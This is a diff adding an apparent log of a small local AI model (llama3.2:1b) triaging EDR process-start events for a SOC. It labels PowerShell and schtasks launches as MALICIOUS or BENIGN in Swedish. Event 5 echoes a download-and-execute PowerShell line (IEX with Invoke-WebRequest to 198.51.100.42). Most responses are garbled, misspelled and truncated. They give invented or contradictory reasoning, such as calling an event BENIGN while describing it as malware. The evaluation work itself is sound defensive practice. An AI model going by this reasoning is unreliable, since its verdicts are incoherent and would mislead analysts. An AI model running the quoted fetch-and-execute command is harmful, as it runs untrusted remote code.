@@ -1,0 +1,117 @@
+Kör AI-triage med modell: llama3.2:1b
+Promptfil: prompts/prompt_v1.txt
+==================================================
+
+--- EVENT 1 ---
+Som SOC-analytiker kan jag analysera den här EDR-telemetri (NEW_PROCESS) i JSON-format som du gett till mig.
+
+Händelsen är MALICIOUS.
+
+Motivering:
+
+* Event_id 1 är ett nytt event som inkommit.
+* Routing: Event_type "NEW_PROCESS" indikerar en ny process som startats.
+* Hostname "desktop-kzh6lf1" är en Windows-bärare som kan ha en angräffad process.
+* Filen "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe" är en PowerShell-fil som kan ha angraffts.
+* PARENT_PROCESS "C:\\Windows
+
+--- EVENT 2 ---
+Som SOC-analytiker kan jag analysera den här EDR-telemetri (NEW_PROCESS) i JSON-format och här är min analys:
+
+Händelsen är MALICIOUS.
+
+Motivering: Den här händelsen är sannoligt MALICIOUS eftersom den innehåller följande tecken på att den är skriven av ett malakompetentt hotbrukare:
+
+* Upprepa av en specifik URI (198.51.100.42) som kan vara en källa till malware.
+* Upprepa av en specifik kommando (Start-Process) som kan vara en del av malware.
+* Upprepa av en spec
+
+--- EVENT 3 ---
+Som SOC-analytiker kan jag analysera EDR-telemetri i JSON-format för att identifiera eventen "MALICIOUS" eller "BENIGN". Händelsen "NEW_PROCESS" med följande telemetri kan tyda på att det är en angräffad process som kan vara skadlig.
+
+Förutom "NEW_PROCESS" kan händelsen också vara orsakad av andra faktorer som kan vara skadliga, såsom:
+
+* Angräffad programvara eller data
+* Angräffad systemrörelser eller -användare
+* Angräffad systeminformation eller -configuration
+
+Motivering för att händelsen
+
+--- EVENT 4 ---
+Som SOC-analytiker är det här EDR-telemetri ett tecken på potentialiteten att ett malware-prototyp kan ha inträttat. Händelsen är BENIGN, men det är viktigt att överväga flera faktorer som kan bidra till att händelsen verkar sann. 
+
+Förutom att det är en NEW_PROCESS, som är ett vanligt tecken för att en ny process startas, kan det vara värt att se till att processen har rätt rörelse och inte bara en random start. Detta kan tyda på att processen är en del av en malware-attack. 
+
+Detta är inte en säkerhetsf
+
+--- EVENT 5 ---
+Som SOC-analytiker kan jag analysera den här EDR-telemetri (NEW_PROCESS) i JSON-format som följer:
+
+```
+{
+  "event_id": 5,
+  "routing": {
+    "event_type": "NEW_PROCESS",
+    "hostname": "desktop-kzh6lf1"
+  },
+  "event": {
+    "FILE_PATH": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "PARENT_PROCESS": "C:\\Windows\\System32\\cmd.exe",
+    "COMMAND_LINE": "powershell.exe -ExecutionPolicy Bypass -Command \"IEX (iwr 'http://198.51.100.42/
+
+--- EVENT 6 ---
+Som SOC-analytiker kan jag analysera EDR-telemetri i JSON-format för att identifiera eventen som är MALICIOUS eller BENIGN. Här är min analys:
+
+* Event_id: 6, som är ett vanligt id för EDR-telemetri, men inte specifikt för malware eller benigna event.
+* Routing: event_type = "NEW_PROCESS", som indikerar en ny process som har anslutts till systemen.
+* Hostname: "desktop-kzh6lf1", som kan vara en anslutning till en anslutningssystem eller en anslutning till en kundsystem.
+* FILE_PATH: "C:\\Windows\\System32
+
+--- EVENT 7 ---
+Som SOC-analytiker kan jag analysera EDR-telemetri i JSON-format för att identifiera eventen som är MALICIOUS eller BENIGN. Här är min analys:
+
+Event ID: 7 (eller 8, beroende på versionen av EDR-systemet)
+Routing:
+- Event_type: NEW_PROCESS (detta är ett allmänt tecken på en ny process som skapas)
+- Hostname: desktop-kzh6lf1 (detta är en namn på en dator som är ansluten till EDR-systemet)
+Event:
+- FILE_PATH: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe (detta
+
+--- EVENT 8 ---
+Som SOC-analytiker kan jag analysera EDR-telemetri i JSON-format för att identifiera eventen som är MALICIOUS eller BENIGN. Här är min analys:
+
+Event ID: 8 (eller event_id: 8)
+Routing:
+- Event_type: NEW_PROCESS (detta är en typ av event som kan vara korrekt eller felaktig)
+- Hostname: desktop-kzh6lf1 (detta är en hostname som kan vara korrekt eller felaktig)
+- PARENT_PROCESS: C:\\Windows\\explorer.exe (detta är en process som kan vara korrekt eller felaktig)
+- COMMAND_LINE: powershell.exe -NoProfile -Command "
+
+--- EVENT 9 ---
+Som SOC-analytiker är det här en EDR-telemetri (NEW_PROCESS) i JSON-format:
+
+* Event ID: 9 (detta är ett vanligt event-id för nytt processstart)
+* LC-Detektion namn: Non-Interaktive PowerShell Process Spawned (detta är en typ av angräpp som kan skapa osvensk processer)
+* Routing:
+ + Event typ: NEW_PROCESS (detta är ett vanligt event för nytt processstart)
+ + Hostnamn: desktop-krh6lf1 (detta är en angräpp som kan skapa processer på en Windows-baserad systemd)
+* Event:
+ + Filnamn:
+
+--- EVENT 10 ---
+Som SOC-analytiker är det här en EDR-telemetri (NEW_PROCESS) i JSON-format:
+
+* Event ID: 10 (detta är ett vanligt event-id för nytt processstart)
+* LC-Detektion namn: Non-Interaktive PowerShell Process Spawned (detta är en typ av angräpp som kan skapa osvensk processer)
+* Routing:
+ + Event typ: NEW_PROCESS (detta är ett vanligt event för nytt processstart)
+ + Hostnamn: desktop-krh6lf1 (detta är en angräpp som kan skapa processer på en Windows-baserad systemd)
+* Event:
+ + Filnamn:
+
+--- EVENT 11 ---
+Som SOC-analytiker kan jag analysera den här EDR-telemetri (NEW_PROCESS) i JSON-format och här är min analys:
+
+Händelsen är MALICIOUS.
+
+Motivering: Telemetriet innehåller information om att en process, schtasks.exe, har skapats på ett sätt som kan tyda på att det är ett skadlig program. Detta är ett allmänt tecken på att en malware-anslutning har skapats. EDR-telemetrierna är vanliga i SOC-analys och används för att identifiera och rapportera på potentiala hot.
